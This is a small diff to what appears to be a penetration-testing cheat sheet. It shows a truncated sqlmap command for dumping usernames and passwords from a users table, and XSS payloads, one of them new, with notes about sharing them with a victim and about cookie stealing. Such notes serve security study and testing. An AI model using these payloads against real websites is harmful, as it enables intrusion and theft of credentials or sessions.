@@ -87,6 +87,8 @@ sqlmap -r /home/kali/Desktop/response.txt --dbms=sqlite -T users -C username,pas
 - Reflected XSS (Use stored XSS payload in URL and share with victim)
 ```
 "><script>alert('You are hacked!')</script>
+
+<svg onload=alert(1)>
 ```
 - Stored XSS (Cookie stealing)
 ```
